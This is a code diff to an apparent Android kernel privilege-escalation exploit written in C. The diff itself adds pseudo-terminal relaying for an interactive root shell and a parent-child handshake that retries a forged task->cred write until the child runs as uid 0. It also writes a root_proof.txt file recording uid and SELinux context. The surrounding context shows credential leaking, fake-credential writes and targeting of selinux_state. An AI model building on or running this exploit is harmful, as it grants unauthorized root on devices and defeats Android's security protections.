@@ -72,6 +72,8 @@
 #include <sys/mman.h>
 #include <sys/mount.h>
 #include <sys/socket.h>
+#include <sys/ioctl.h>
+#include <termios.h>
 #include <sys/syscall.h>
 #include <sys/wait.h>
 #include <sys/prctl.h>
@@ -683,9 +685,137 @@ static int g_samsung_stage;
 static int g_probe;
 static int g_selinux_target; /* single write goes to selinux_state */
 static unsigned long long g_child_task;
+/* pty plumbing: the parent keeps the master, the child gets the slave as
+ * fd 9 and the parent relays master <-> terminal.  The child's stdout no
+ * longer has to be inherited correctly for its output to be seen. */
+static int g_pty_master = -1;
+static int g_pty_slave = -1;
+static int g_use_pty;
 static unsigned g_t_page_alloc, g_t_page_free;
 
 static void logf(const char *fmt, ...);
+
+static int pty_open(int *mp, int *sp)
+{
+    int m = -1, s = -1;
+    char name[128];
+    char *nm;
+
+    m = posix_openpt(O_RDWR | O_NOCTTY);
+    if (m < 0)
+    {
+        m = open("/dev/ptmx", O_RDWR | O_NOCTTY);
+        if (m < 0)
+            return -1;
+    }
+    (void)grantpt(m);
+    (void)unlockpt(m);
+    nm = ptsname(m);
+    if (!nm)
+        return -1;
+    snprintf(name, sizeof(name), "%s", nm);
+    s = open(name, O_RDWR | O_NOCTTY);
+    if (s < 0)
+        return -1;
+    {
+        struct winsize ws;
+
+        memset(&ws, 0, sizeof(ws));
+        ws.ws_row = 40;
+        ws.ws_col = 120;
+        (void)ioctl(m, TIOCSWINSZ, &ws);
+    }
+    *mp = m;
+    *sp = s;
+    return 0;
+}
+
+static ssize_t read_full(int fd, void *buf, size_t n)
+{
+    size_t got = 0;
+
+    while (got < n)
+    {
+        ssize_t r = read(fd, (char *)buf + got, n - got);
+
+        if (r > 0)
+        {
+            got += (size_t)r;
+            continue;
+        }
+        if (r == 0)
+            break;
+        if (errno == EINTR)
+            continue;
+        return -1;
+    }
+    return (ssize_t)got;
+}
+
+/* Android has no /bin/sh, so popen()/system() cannot be used here. */
+static int run_sh(const char *cmd, char *out, size_t outlen)
+{
+    int pfd[2];
+    pid_t p;
+    size_t got = 0;
+
+    if (!out || outlen == 0)
+        return -1;
+    out[0] = 0;
+    if (pipe(pfd) != 0)
+        return -1;
+    p = fork();
+    if (p < 0)
+    {
+        close(pfd[0]);
+        close(pfd[1]);
+        return -1;
+    }
+    if (p == 0)
+    {
+        close(pfd[0]);
+        dup2(pfd[1], 1);
+        dup2(pfd[1], 2);
+        if (pfd[1] > 2)
+            close(pfd[1]);
+        execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
+        _exit(127);
+    }
+    close(pfd[1]);
+    while (got + 1 < outlen)
+    {
+        ssize_t r = read(pfd[0], out + got, outlen - got - 1);
+
+        if (r > 0)
+            got += (size_t)r;
+        else if (r == 0)
+            break;
+        else if (errno == EINTR)
+            continue;
+        else
+            break;
+    }
+    out[got] = 0;
+    close(pfd[0]);
+    waitpid(p, NULL, 0);
+    return (int)got;
+}
+
+static void dump_file(const char *path)
+{
+    char buf[2048];
+    int fd, n;
+
+    fd = open(path, O_RDONLY);
+    if (fd < 0)
+        return;
+    n = (int)read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return;
+    buf[n] = 0;
+    logf("--- %s ---\n%s--- end %s ---\n", path, buf, path);
+}
 
 static void slab_usage(const char *tag)
 {
@@ -3760,6 +3890,12 @@ static unsigned long long leak_cred(unsigned char *raw,
             close(g2);
             dup2(s2, 4);
             close(s2);
+            if (g_pty_slave >= 0 && g_pty_slave != 9)
+            {
+                /* fd 9 carries the pty slave into the exec'd child */
+                dup2(g_pty_slave, 9);
+                close(g_pty_slave);
+            }
             pin(g_cpu);
             if (read(3, &ch, 1) != 1)
                 _exit(126);
@@ -3933,11 +4069,30 @@ static int wait_child_main(const char *mode, int samsung)
     int hello = CHILD_HELLO;
 
     pin(g_cpu);
+    /*
+     * Take over the pty slave the parent handed over (fd 9) before a
+     * single byte is printed: from here on every line this child writes
+     * travels through the pty and the parent relays the master to the
+     * terminal, so the child no longer depends on its stdout having been
+     * inherited correctly.
+     */
+    if (g_use_pty)
+    {
+        if (setsid() < 0)
+            logf("[child] setsid failed: %s\n", strerror(errno));
+        if (ioctl(9, TIOCSCTTY, 0) < 0)
+            logf("[child] TIOCSCTTY failed: %s\n", strerror(errno));
+        dup2(9, 0);
+        dup2(9, 1);
+        dup2(9, 2);
+        if (9 > 2)
+            close(9);
+        logf("[child] pty attached\n");
+    }
     if (write(4, &hello, sizeof(hello)) != sizeof(hello))
         _exit(130);
     if (read(3, &ch, 1) != 1)
         _exit(131);
-    close(3);
 
     memset(&rep, 0, sizeof(rep));
     rep.magic = CHILD_MAGIC;
@@ -3952,9 +4107,31 @@ static int wait_child_main(const char *mode, int samsung)
      * (setresgid/setuid/exec) never returns.
      */
     (void)write(4, &rep, sizeof(rep));
-    close(4);
     logf("[child] A2 report sent uid=%d euid=%d\n", rep.uid, rep.euid);
     child_note("B-report");
+    /*
+     * Two phase handshake.  The parent looks at the uid this child
+     * reports and only releases it once the cred swap is proven.  It may
+     * also send 'R' to ask for a fresh report after another swap.
+     */
+    for (;;)
+    {
+        if (read(3, &ch, 1) != 1)
+        {
+            logf("[child] no approval from the parent; aborting\n");
+            _exit(133);
+        }
+        if (ch == 'X')
+            break;
+        if (ch != 'R')
+            continue;
+        rep.uid = (int)syscall(SYS_getuid);
+        rep.euid = (int)syscall(SYS_geteuid);
+        (void)write(4, &rep, sizeof(rep));
+        logf("[child] A3 re-reported uid=%d euid=%d\n", rep.uid, rep.euid);
+    }
+    child_note("C-approved");
+    close(3);
 
     if (!strcmp(mode, "fake"))
     {
@@ -4071,6 +4248,36 @@ static int wait_child_main(const char *mode, int samsung)
     logf("[child] D setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
          rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid);
     log_proc_ids(getpid());
+    {
+        char path[64], buf[512], ctx[160];
+        int fd, n, cfd;
+        ssize_t r;
+
+        snprintf(path, sizeof(path), "/data/local/tmp/root_proof.txt");
+        snprintf(ctx, sizeof(ctx), "?");
+        cfd = open("/proc/self/attr/current", O_RDONLY);
+        if (cfd >= 0)
+        {
+            r = read(cfd, ctx, sizeof(ctx) - 1);
+            close(cfd);
+            if (r > 0)
+                ctx[r] = 0;
+            else
+                ctx[0] = 0;
+        }
+        n = snprintf(buf, sizeof(buf),
+                     "uid=%d euid=%d gid=%d egid=%d securebits=0x%x selinux=%s\n",
+                     (int)syscall(SYS_getuid), (int)syscall(SYS_geteuid),
+                     (int)syscall(SYS_getgid), (int)syscall(SYS_getegid),
+                     (unsigned)syscall(SYS_prctl, 28, 0, 0, 0, 0), ctx);
+        fd = open(path, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        if (fd >= 0)
+        {
+            (void)write(fd, buf, (size_t)n);
+            (void)fsync(fd);
+            close(fd);
+        }
+    }
     logf("[child] E exec sh\n");
     child_note("E-exec");
     if (rep.setuid_ret != 0 || rep.reuid != 0)
@@ -4353,6 +4560,21 @@ int main(int argc, char **argv)
     }
     prefill_timers(PREFILL_TIMERS);
 
+    if (!g_probe)
+    {
+        if (pty_open(&g_pty_master, &g_pty_slave) == 0)
+        {
+            g_use_pty = 1;
+            logf("[+] pty ready master=%d slave=%s\n", g_pty_master,
+                 ptsname(g_pty_master));
+        }
+        else
+        {
+            logf("[!] pty setup failed (%s); plain pipes only\n",
+                 strerror(errno));
+        }
+    }
+
     pid_t C = -1;
     int go_fd = -1, st_fd = -1;
     unsigned long long R = leak_cred(raw, &C, &go_fd, &st_fd, shell_mode,
@@ -4546,26 +4768,18 @@ int main(int argc, char **argv)
          * truth: retry the cred swap until the child really runs as uid 0.
          */
         {
-            int published = 0;
-
-            for (int a = 0; a < 4 && !published; a++)
-            {
-                if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
-                                raw, &fc))
-                    park_forever("fake cred write failed");
-                logf("[+] fake cred A=%#llx attempt %d/4\n", fc.A, a + 1);
-                usleep(400000);
-                if (proc_uid_at(C, 0) == 0)
-                {
-                    published = 1;
-                    break;
-                }
-                logf("[!] fake cred not published yet (child uid=%d); "
-                     "retrying\n", proc_uid_at(C, 0));
-            }
-            if (!published)
-                park_forever("fake cred never published");
-            logf("[+] fake cred published, child uid=0\n");
+            /*
+             * One swap up front.  /proc/<pid>/status reports real_cred, a
+             * different pointer than task->cred, so the old /proc check
+             * could never confirm a swap that actually worked.  The child
+             * itself is the ground truth: the handshake below asks for its
+             * own uid and retries the swap when it is still not root.
+             */
+            if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
+                            raw, &fc))
+                park_forever("fake cred write failed");
+            logf("[+] fake cred A=%#llx written to task->cred=%#llx\n", fc.A,
+                 g_child_task + OFF_TASK_CRED);
         }
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
              SELINUX_STATE_STATIC + g_slide);
@@ -4610,42 +4824,88 @@ int main(int argc, char **argv)
 
     if (write(go_fd, "A", 1) != 1)
         logf("[!] child wake write failed\n");
-    close(go_fd);
 
     {
         struct child_report rep;
-        struct pollfd pf = {.fd = st_fd, .events = POLLIN};
-        ssize_t rn = -1;
+        int ok = 0;
+        int round;
 
-        if (poll(&pf, 1, 10000) > 0)
-            rn = read(st_fd, &rep, sizeof(rep));
-        close(st_fd);
-        if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
+        memset(&rep, 0, sizeof(rep));
+        for (round = 0; round < 4; round++)
         {
-            logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
-                 rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
-                 rep.ruid, rep.reuid, rep.rsuid);
-            if (rep.setuid_ret != 0 || rep.reuid != 0)
-                logf("[!] child did not reach euid 0\n");
-        }
-        else
-        {
+            struct pollfd pf = {.fd = st_fd, .events = POLLIN};
+            ssize_t rn = -1;
+
+            if (poll(&pf, 1, 20000) > 0)
+                rn = read_full(st_fd, &rep, sizeof(rep));
+            if (rn == (ssize_t)sizeof(rep) && rep.magic == CHILD_MAGIC)
+            {
+                logf("[+] child report uid=%d euid=%d setuid(0)=%d errno=%d "
+                     "resuid=%d/%d/%d\n",
+                     rep.uid, rep.euid, rep.setuid_ret, rep.setuid_errno,
+                     rep.ruid, rep.reuid, rep.rsuid);
+                ok = 1;
+                if (rep.uid == 0 || rep.euid == 0)
+                    break;
+                logf("[!] child is not uid 0 yet (uid=%d euid=%d)\n", rep.uid,
+                     rep.euid);
+                if (!g_fake_stage)
+                    break;
+                {
+                    struct plant_res fc2;
+
+                    memset(&fc2, 0, sizeof(fc2));
+                    if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
+                                    raw, &fc2))
+                        park_forever("fake cred write failed");
+                    logf("[+] fake cred A=%#llx rewritten, asking the child to "
+                         "re-report\n", fc2.A);
+                }
+                if (write(go_fd, "R", 1) != 1)
+                    break;
+                continue;
+            }
             logf("[!] child report missing (n=%zd)\n", rn);
             log_proc_ids(C);
             log_proc_read(C, "wchan");
             log_proc_read(C, "syscall");
             log_proc_read(C, "stack");
-            (void)system("dmesg 2>/dev/null | tail -60");
+            {
+                char out[4096];
+
+                if (run_sh("dmesg 2>/dev/null | tail -60", out, sizeof(out)) > 0)
+                    logf("%s", out);
+            }
             logf("[!] child state dumped\n");
+            break;
         }
+        close(st_fd);
+        if (!ok)
+        {
+            close(go_fd);
+            park_forever("child did not report after the wake");
+        }
+        if (rep.uid != 0 && rep.euid != 0)
+        {
+            logf("[!] child is not root (uid=%d euid=%d); not releasing it\n",
+                 rep.uid, rep.euid);
+            close(go_fd);
+            park_forever("child did not reach uid 0");
+        }
+        logf("[+] child confirmed uid=0; releasing it\n");
+        if (write(go_fd, "X", 1) != 1)
+            logf("[!] child release write failed\n");
+        close(go_fd);
     }
 
     {
         int st = 0;
         int got = 0;
+        int stdin_live = 1;
         long t0 = now_ms();
+        long deadline = g_use_pty ? 900000L : 15000L;
 
-        while (now_ms() - t0 < 15000)
+        while (now_ms() - t0 < deadline)
         {
             pid_t w = waitpid(C, &st, WNOHANG);
 
@@ -4656,7 +4916,51 @@ int main(int argc, char **argv)
             }
             if (w < 0)
                 break;
-            usleep(200000);
+            if (!g_use_pty)
+            {
+                usleep(200000);
+                continue;
+            }
+            {
+                struct pollfd pf[2];
+                int n;
+
+                pf[0].fd = g_pty_master;
+                pf[0].events = POLLIN;
+                pf[0].revents = 0;
+                pf[1].fd = STDIN_FILENO;
+                pf[1].events = stdin_live ? POLLIN : 0;
+                pf[1].revents = 0;
+                n = poll(pf, 2, 200);
+                if (n <= 0)
+                    continue;
+                if (pf[0].revents & (POLLIN | POLLHUP | POLLERR))
+                {
+                    char buf[4096];
+                    ssize_t r = read(g_pty_master, buf, sizeof(buf));
+
+                    if (r > 0)
+                        (void)!write(STDOUT_FILENO, buf, (size_t)r);
+                    else if (r == 0)
+                        break;
+                    else if (errno == EINTR)
+                        continue;
+                    else
+                        break;   /* EIO: the child closed the pty */
+                }
+                if (stdin_live && (pf[1].revents & (POLLIN | POLLHUP | POLLERR)))
+                {
+                    char buf[4096];
+                    ssize_t r = read(STDIN_FILENO, buf, sizeof(buf));
+
+                    if (r > 0)
+                        (void)!write(g_pty_master, buf, (size_t)r);
+                    else if (r == 0)
+                        stdin_live = 0;
+                    else if (errno != EINTR)
+                        stdin_live = 0;
+                }
+            }
         }
         if (got)
         {
@@ -4677,6 +4981,8 @@ int main(int argc, char **argv)
             log_proc_read(C, "stack");
         }
     }
+    dump_file("/data/local/tmp/child_step.txt");
+    dump_file("/data/local/tmp/root_proof.txt");
     if (g_fake_stage)
         park_forever("fake cred page held; reboot to clean");
     if (g_held)
